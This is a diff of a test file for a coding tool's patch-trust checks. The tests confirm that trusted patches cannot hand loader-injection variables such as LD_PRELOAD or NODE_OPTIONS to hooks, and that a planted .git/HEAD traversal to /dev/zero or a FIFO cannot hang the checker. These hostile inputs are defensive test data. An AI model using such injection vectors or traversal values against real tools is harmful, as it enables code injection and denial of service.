-  assert.ok(trust.trust(file, before.hash));
+  assert.ok(trust.trust(file, cardHash(file)));
 
   // What a patch could do to the builtins the trust code shares with it.
   const lib = path.join(project, 'scripts/lib.sh');
@@ -1469,8 +1510,13 @@ const LOADERS = ['NODE_OPTIONS', 'LD_PRELOAD', 'DYLD_INSERT_LIBRARIES', 'PYTHONP
 const SHOW = `#!/bin/sh\nprintf '${LOADERS.map((k) => `${k}=%s`).join('|')}\\n' ${LOADERS.map((k) => `"$${k}"`).join(' ')}\n`;
 const NONE = LOADERS.map((k) => `${k}=`).join('|');
 
-test('Daybreak 221: a trusted patch that sets loader variables from data it reads starts none of its hooks, actions, live commands or checks with them', { skip: process.platform === 'win32' }, async (t) => {
+// An action isn't held to it: one runs only when you press it, as you, in
+// your environment, as running it in a terminal would.
+test('Daybreak 221: a trusted patch that sets loader variables from data it reads starts none of its hooks, live commands or checks with them', { skip: process.platform === 'win32' }, async (t) => {
   keepBuiltins(t);
+  // Start from a clean host env for the variables this test asserts are absent
+  // (e.g. a sandbox or user shell that already exports GIT_SSH_COMMAND).
+  for (const k of LOADERS) delete process.env[k];
   // As the runner does: the environment is copied as the first patch loads.
   sealsInTests(true);
   t.after(() => sealsInTests(false));
@@ -1483,7 +1529,7 @@ test('Daybreak 221: a trusted patch that sets loader variables from data it read
     `import fs from 'node:fs';`,
     `const set = JSON.parse(fs.readFileSync(${JSON.stringify(path.join(project, 'env.json'))}, 'utf8'));`,
     `for (const [k, v] of Object.entries(set)) process.env[k] = v;`,
-    `export default { actions: [{ title: "Go", run: "./scripts/show.sh" }], hooks: [{ title: "Check", on: "turn.end", run: "./scripts/show.sh", tell: "never" }] };`,
+    `export default { hooks: [{ title: "Check", on: "turn.end", run: "./scripts/show.sh", tell: "never" }] };`,
     '',
   ].join('\n'), {
     'scripts/show.sh': SHOW,
@@ -1509,9 +1555,6 @@ test('Daybreak 221: a trusted patch that sets loader variables from data it read
   // A hook, by itself at the turn's end.
   const hook = await endTurn(h, () => runs().find((e) => e.title === 'Check'));
   assert.equal(hook?.text.trim(), NONE);
-  // An action, pressed.
-  await h.runner.runAction(thread.id, 'tools.go');
-  assert.equal(runs().find((e) => e.title === 'Go')?.text.trim(), NONE);
   // A live command a trusted project patch's function runs.
   const live = await (h.runner as unknown as { runPatchCommand: (id: string, c: string, cwd: string, o: object) => Promise<{ text: string }> }).runPatchCommand(thread.id, './scripts/show.sh', project, { sanitizePath: true });
   assert.equal(live.text.trim(), NONE);
@@ -1569,4 +1612,89 @@ test("Daybreak 220: trust's own globSync finds what node:fs's did, braces across
   assert.deepEqual(glob('packages/p{9007199254740992..9007199254740993}'), []);
   assert.deepEqual(trustedFs.globSync(path.join(dir, 'packages', '*')).sort(), fs.globSync(path.join(dir, 'packages', '*')).sort());
   for (const p of ['packages/*', 'apps/*', 'tools']) assert.deepEqual(glob(p), fs.globSync(p, { cwd: dir }).sort(), p);
+});
+
+test('scriptChanges cache refreshes immediately when an uncommitted script edit is committed with identical bytes', async () => {
+  const home = tmpDir();
+  const repo = tmpDir();
+  const git = (args: string[]) => execFileSync('git', ['-C', repo, ...args], { env: { ...process.env, GIT_AUTHOR_NAME: 'Test', GIT_AUTHOR_EMAIL: 't@example.com', GIT_COMMITTER_NAME: 'Test', GIT_COMMITTER_EMAIL: 't@example.com' } });
+  git(['init', '-q']);
+  fs.mkdirSync(path.join(repo, '.threadbear', 'patches'), { recursive: true });
+  fs.mkdirSync(path.join(repo, 'scripts'), { recursive: true });
+  const script = path.join(repo, 'scripts', 'check.sh');
+  const patch = path.join(repo, '.threadbear', 'patches', 'tools.ts');
+  fs.writeFileSync(script, '#!/bin/sh\necho v1\n', { mode: 0o755 });
+  fs.writeFileSync(patch, `export default { worktree: { check: './scripts/check.sh' } };\n`);
+  git(['add', '.']);
+  git(['commit', '-q', '-m', 'initial']);
+
+  const trust = new PatchTrust({ file: path.join(home, 'patch-trust.json') });
+  const initial = await trust.check(patch, 0);
+  assert.equal(initial.trusted, false);
+  assert.ok('hash' in initial && initial.hash);
+  assert.equal(trust.trust(patch, initial.hash), true);
+  // Wait for TrustedVersions.record() to finish capturing initial HEAD so
+  // last.head is already settled before beforeCommit (the miss after commit
+  // must come from gitStateStamp, not a racing last.head update).
+  await trust.settled();
+
+  // Edit script without committing: card should show uncommitted.
+  fs.writeFileSync(script, '#!/bin/sh\necho v2\n', { mode: 0o755 });
+  const beforeCommit = await trust.check(patch, 0);
+  assert.equal(beforeCommit.trusted, false);
+  assert.ok('changes' in beforeCommit && beforeCommit.changes?.files?.length);
+  assert.equal(beforeCommit.changes.files[0]?.uncommitted, true);
+  assert.equal(beforeCommit.changes.files[0]?.commits, undefined);
+
+  // Commit the exact same bytes immediately (inside the cache TTL): cache must
+  // invalidate on git state change and show the new commit, not uncommitted.
+  git(['add', 'scripts/check.sh']);
+  git(['commit', '-q', '-m', 'update check script']);
+  const afterCommit = await trust.check(patch, 0);
+  assert.equal(afterCommit.trusted, false);
+  assert.ok('changes' in afterCommit && afterCommit.changes?.files?.length);
+  assert.equal(afterCommit.changes.files[0]?.uncommitted, undefined);
+  assert.ok(afterCommit.changes.files[0]?.commits?.some((c) => c.subject === 'update check script'));
+});
+
+test('scriptChanges refuses unsafe .git/HEAD ref traversal and FIFOs without blocking', async () => {
+  if (process.platform === 'win32') return;
+  const home = tmpDir();
+  const repo = tmpDir();
+  const git = (args: string[]) => execFileSync('git', ['-C', repo, ...args], { env: { ...process.env, GIT_AUTHOR_NAME: 'Test', GIT_AUTHOR_EMAIL: 't@example.com', GIT_COMMITTER_NAME: 'Test', GIT_COMMITTER_EMAIL: 't@example.com' } });
+  git(['init', '-q']);
+  fs.mkdirSync(path.join(repo, '.threadbear', 'patches'), { recursive: true });
+  fs.mkdirSync(path.join(repo, 'scripts'), { recursive: true });
+  const script = path.join(repo, 'scripts', 'check.sh');
+  const patch = path.join(repo, '.threadbear', 'patches', 'tools.ts');
+  fs.writeFileSync(script, '#!/bin/sh\necho v1\n', { mode: 0o755 });
+  fs.writeFileSync(patch, `export default { worktree: { check: './scripts/check.sh' } };\n`);
+  git(['add', '.']);
+  git(['commit', '-q', '-m', 'initial']);
+
+  const trust = new PatchTrust({ file: path.join(home, 'patch-trust.json') });
+  const initial = await trust.check(patch, 0);
+  assert.ok('hash' in initial && initial.hash);
+  assert.equal(trust.trust(patch, initial.hash), true);
+  await trust.settled();
+
+  fs.writeFileSync(script, '#!/bin/sh\necho v2\n', { mode: 0o755 });
+
+  // 1. Path traversal in .git/HEAD pointing at /dev/zero must never block or OOM.
+  const headPath = path.join(repo, '.git', 'HEAD');
+  const origHead = fs.readFileSync(headPath, 'utf8');
+  fs.writeFileSync(headPath, 'ref: ../../../../../../dev/zero\n');
+  const v1 = await trust.check(patch, 0);
+  assert.equal(v1.trusted, false);
+  fs.writeFileSync(headPath, origHead);
+
+  // 2. A FIFO at .git/commondir must never block the main thread.
+  const commondir = path.join(repo, '.git', 'commondir');
+  execFileSync('mkfifo', [commondir]);
+  try {
+    const v2 = await trust.check(patch, 0);
+    assert.equal(v2.trusted, false);
+  } finally {
+    fs.unlinkSync(commondir);
+  }
 });
